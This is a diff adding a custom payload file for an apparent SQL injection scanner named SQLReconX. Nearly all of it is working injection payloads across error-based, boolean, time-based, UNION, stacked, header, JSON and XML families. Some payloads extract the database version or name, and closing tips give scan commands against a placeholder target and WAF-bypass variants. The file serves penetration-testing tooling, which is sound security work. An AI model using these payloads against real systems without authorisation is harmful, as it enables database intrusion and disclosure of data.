@@ -1,0 +1,104 @@
+# =============================================================================
+# SQLReconX — Custom Payload File
+# =============================================================================
+# Format: one payload per line
+# Lines starting with # are comments — ignored
+# Empty lines are ignored
+#
+# OPTION 1: Raw payload (no prefix) → goes into the "error" family by default
+# OPTION 2: family:payload → targets a specific detection type
+#
+# Supported families:
+#   error        - SQL error-based injection
+#   boolean      - Boolean blind injection (true/false pairs)
+#   time         - Time-based blind injection
+#   union        - UNION-based injection
+#   stacked      - Stacked query injection
+#   header       - HTTP header injection
+#   json         - JSON body injection
+#   xml          - XML body injection
+#   oob          - Out-of-band injection
+#   second_order - Second-order injection
+#
+# Custom payloads run FIRST before built-in payloads.
+# =============================================================================
+
+# ── Error-Based ───────────────────────────────────────────────────────────────
+
+# Raw payloads (no prefix) → treated as error family
+'
+')
+' --
+' #
+
+# With explicit prefix
+error:' AND extractvalue(1,concat(0x7e,version()))-- -
+error:' AND updatexml(1,concat(0x7e,database()),1)-- -
+error:' AND 1=CONVERT(int,(SELECT TOP 1 DB_NAME()))-- -
+error:' AND CAST((SELECT version()) AS INT)-- -
+
+# ── Boolean Blind ─────────────────────────────────────────────────────────────
+# Note: boolean payloads are used as-is for differential testing
+
+boolean:1' AND '1'='1
+boolean:1' AND '1'='2
+boolean:1 AND 1=1-- -
+boolean:1 AND 1=2-- -
+boolean:' AND 1=1-- -
+boolean:' AND 1=2-- -
+
+# ── Time-Based ────────────────────────────────────────────────────────────────
+
+time:1' AND SLEEP(5)-- -
+time:1'; WAITFOR DELAY '0:0:5'-- -
+time:1' AND (SELECT 1 FROM pg_sleep(5))-- -
+time:1' AND RANDOMBLOB(500000000)-- -
+
+# ── UNION ─────────────────────────────────────────────────────────────────────
+
+union:' UNION SELECT NULL-- -
+union:' UNION SELECT NULL,NULL-- -
+union:' UNION SELECT NULL,NULL,NULL-- -
+
+# ── Stacked Queries ───────────────────────────────────────────────────────────
+
+stacked:1'; SELECT SLEEP(0)-- -
+stacked:1'; SELECT 1-- -
+
+# ── Header Injection ──────────────────────────────────────────────────────────
+
+header:' OR '1'='1
+header:' AND SLEEP(5)-- -
+header:127.0.0.1' OR '1'='1
+
+# ── JSON Body ─────────────────────────────────────────────────────────────────
+
+json:' OR '1'='1
+json:1 AND SLEEP(5)-- -
+
+# ── XML Body ──────────────────────────────────────────────────────────────────
+
+xml:' OR '1'='1
+xml:1 AND SLEEP(5)-- -
+
+# =============================================================================
+# TIPS:
+#
+# 1. Validate this file first:
+#      sqlreconx validate-payloads my_payloads.txt
+#
+# 2. Use during scan:
+#      sqlreconx scan "http://target.com/item?id=1" --payloads my_payloads.txt
+#
+# 3. Combine with profile:
+#      sqlreconx scan "http://target.com/item?id=1" \
+#        --payloads my_payloads.txt \
+#        --profile balanced
+#
+# 4. WAF bypass payloads example:
+#      error:' /*!AND*/ 1=CONVERT(int,(SELECT @@version))-- -
+#      error:'/**/AND/**/1=CONVERT(int,(SELECT/**/@@version))-- -
+#
+# 5. Target-specific payloads:
+#      error:' AND 1=CTX_DOC.SNIPPET('idx','1',1,1)-- -
+# =============================================================================
